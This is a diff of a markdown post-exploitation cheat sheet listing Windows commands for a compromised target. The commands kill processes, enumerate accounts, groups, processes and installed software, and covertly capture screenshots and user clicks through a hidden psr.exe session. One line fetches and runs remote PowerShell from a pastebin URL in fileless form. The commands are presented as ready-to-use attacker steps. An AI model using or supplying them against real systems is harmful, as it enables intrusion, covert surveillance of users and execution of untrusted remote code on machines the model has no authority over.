@@ -16,39 +16,39 @@
 
 ### :octocat: Host-Enumeration
 
-Stop remote process(s) - **Privileges:** UserLand
+Stop remote process(s) 🔑 **Privileges Required:** UserLand
 
     Taskkill /F /IM Python.exe
 
-Basic target host enumeration - **Privileges:** UserLand
+Basic target host enumeration 🔑 **Privileges Required:** UserLand
 
     systeminfo|findstr "Host OS Type"
 
-List Host Schedule Tasks. - **Privileges:** UserLand
+List Host Schedule Tasks. 🔑 **Privileges Required:** UserLand
 
     cmd /R schtasks|findstr "Ready Running"
 
-Capture desktop screenshot and save to TMP (FileLess) - **Privileges:** UserLand
+Capture desktop screenshot and save to TMP (FileLess) 🔑 **Privileges Required:** UserLand
 
     iex(iwr("https://pastebin.com/raw/L8BVTDV6"))
 
-List Host Accounts - **Privileges:** UserLand
+List Host Accounts 🔑 **Privileges Required:** UserLand
 
     Get-LocalUser|Select-Object Name,Enabled,Description
 
-List Host Process(s) Running. - **Privileges:** UserLand
+List Host Process(s) Running. 🔑 **Privileges Required:** UserLand
 
     Get-Process|Select-Object Name,Path,Company,Product,StartTime
 
-List Host Groups Available (SID) - **Privileges:** UserLand
+List Host Groups Available (SID) 🔑 **Privileges Required:** UserLand
 
     Get-LocalUser|Select-Object -Property Name,SID,Enabled,PasswordRequired,LastLogon|ft
 
-List Host Applications Installed. - **Privileges:** UserLand
+List Host Applications Installed. 🔑 **Privileges Required:** UserLand
 
     Get-ItemProperty HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* | Select-Object DisplayName, DisplayVersion | Format-Table -AutoSize
 
-Capture screenshots and userclicks for 4 seconds (storage: $Env:TMP) - **Privileges:** UserLand
+Capture screenshots and userclicks for 4 seconds (storage: $Env:TMP) 🔑 **Privileges Required:** UserLand
 
     psr.exe /start /output $Env:TMP\SHot.zip /sc 1 /gui 0;Start-Sleep -Seconds 4;psr.exe /stop
 
